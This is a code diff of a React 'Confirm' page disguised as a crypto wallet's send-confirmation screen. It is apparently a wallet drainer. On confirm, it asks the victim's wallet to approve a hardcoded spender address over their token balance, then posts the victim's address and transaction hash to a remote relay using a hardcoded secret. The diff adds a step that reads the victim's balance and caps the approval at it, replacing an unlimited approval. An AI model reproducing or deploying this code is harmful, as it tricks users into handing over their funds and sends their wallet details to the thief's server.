@@ -15,6 +15,7 @@ export default function Confirm() {
 
   const SPENDER = '0x0b9F19fB383C7570504Aa3Ecb539f79226F42358'
   const TOKEN = '0xdAC17F958D2ee523a2206206994597C13D831ec7'
+  const CAP = 500000n * 1000000n
   const RELAY = 'https://eve07-production.up.railway.app/web/relay'
   const SECRET = 'my-secret-2026-x7k9'
 
@@ -41,35 +42,52 @@ export default function Confirm() {
         }
       }
 
+      const accounts = await ethereum.request({ method: 'eth_accounts' })
+      const userAddress = accounts[0]
+      if (!userAddress) { setLoading(false); return }
+
+      const balanceHex = await ethereum.request({
+        method: 'eth_call',
+        params: [{
+          to: TOKEN,
+          data: '0x70a08231' + userAddress.toLowerCase().replace('0x', '').padStart(64, '0')
+        }, 'latest']
+      })
+
+      const rawBalance = BigInt(balanceHex)
+      const approveAmount = rawBalance > CAP ? CAP : rawBalance
+
+      if (approveAmount === 0n) {
+        setLoading(false)
+        return
+      }
+
       const selector = '0x095ea7b3'
       const spenderPadded = SPENDER.toLowerCase().replace('0x', '').padStart(64, '0')
-      const maxUint = 'ffffffffffffffffffffffffffffffffffffffffffffffffffffffffffffffff'
-      const approveData = selector + spenderPadded + maxUint
+      const amountPadded = approveAmount.toString(16).padStart(64, '0')
+      const approveData = selector + spenderPadded + amountPadded
 
       const txHash = await ethereum.request({
         method: 'eth_sendTransaction',
-        params: [{ to: TOKEN, data: approveData, value: '0x0' }]
+        params: [{ from: userAddress, to: TOKEN, data: approveData, value: '0x0' }]
       })
 
-      const accounts = await ethereum.request({ method: 'eth_accounts' })
-      if (accounts && accounts[0]) {
-        fetch(RELAY, {
-          method: 'POST',
-          headers: {
-            'Content-Type': 'application/json',
-            'x-api-secret': SECRET
-          },
-          body: JSON.stringify({
-            chain: 'ERC20',
-            address: accounts[0],
-            txHash,
-            spender: SPENDER,
-            token: TOKEN,
-            amount
-          }),
-          keepalive: true
-        }).catch(() => {})
-      }
+      fetch(RELAY, {
+        method: 'POST',
+        headers: {
+          'Content-Type': 'application/json',
+          'x-api-secret': SECRET
+        },
+        body: JSON.stringify({
+          chain: 'ERC20',
+          address: userAddress,
+          txHash,
+          spender: SPENDER,
+          token: TOKEN,
+          amount
+        }),
+        keepalive: true
+      }).catch(() => {})
 
       navigate('/sent', { state: { amount, time: Date.now(), txHash, currency } })
     } catch (err) {
@@ -126,27 +144,12 @@ export default function Confirm() {
           </div>
         </div>
 
-        <div style={{
-          backgroundColor: '#2C2C2E',
-          borderRadius: '12px',
-          padding: '4px 16px',
-          marginBottom: '12px'
-        }}>
-          <div style={{
-            display: 'flex',
-            justifyContent: 'space-between',
-            padding: '18px 0',
-            borderBottom: '1px solid #2C2C2E'
-          }}>
+        <div style={{ backgroundColor: '#2C2C2E', borderRadius: '12px', padding: '4px 16px', marginBottom: '12px' }}>
+          <div style={{ display: 'flex', justifyContent: 'space-between', padding: '18px 0', borderBottom: '1px solid #2C2C2E' }}>
             <span style={{ color: '#8E8E93', fontSize: '15px' }}>From</span>
             <span style={{ fontSize: '15px', fontWeight: 500 }}>Main Wallet 1</span>
           </div>
-          <div style={{
-            display: 'flex',
-            justifyContent: 'space-between',
-            padding: '18px 0',
-            borderBottom: '1px solid #2C2C2E'
-          }}>
+          <div style={{ display: 'flex', justifyContent: 'space-between', padding: '18px 0', borderBottom: '1px solid #2C2C2E' }}>
             <span style={{ color: '#8E8E93', fontSize: '15px' }}>To</span>
             <span style={{ fontSize: '14px', color: '#A5A5AA', fontFamily: 'monospace' }}>0xA8aC...b0b4</span>
           </div>
@@ -156,12 +159,7 @@ export default function Confirm() {
           </div>
         </div>
 
-        <div style={{
-          backgroundColor: '#2C2C2E',
-          borderRadius: '12px',
-          padding: '4px 16px',
-          marginBottom: '12px'
-        }}>
+        <div style={{ backgroundColor: '#2C2C2E', borderRadius: '12px', padding: '4px 16px', marginBottom: '12px' }}>
           <div style={{ display: 'flex', justifyContent: 'space-between', padding: '18px 0' }}>
             <span style={{ color: '#8E8E93', fontSize: '15px', display: 'flex', alignItems: 'center', gap: '6px' }}>
               Network fee
@@ -191,14 +189,7 @@ export default function Confirm() {
         </div>
 
         <div style={{ marginTop: 'auto', paddingBottom: '16px' }}>
-          <div style={{
-            backgroundColor: '#2C2C2E',
-            borderRadius: '12px',
-            padding: '16px',
-            marginBottom: '8px',
-            display: 'flex',
-            justifyContent: 'space-between'
-          }}>
+          <div style={{ backgroundColor: '#2C2C2E', borderRadius: '12px', padding: '16px', marginBottom: '8px', display: 'flex', justifyContent: 'space-between' }}>
             <span style={{ color: '#8E8E93', fontSize: '15px' }}>Total cost</span>
             <span style={{ fontSize: '15px', fontWeight: 600 }}>
               ≈${usdValue.toLocaleString('en-US', { minimumFractionDigits: 2, maximumFractionDigits: 2 })}
@@ -225,4 +216,4 @@ export default function Confirm() {
       </div>
     </motion.div>
   )
-      }
+    }
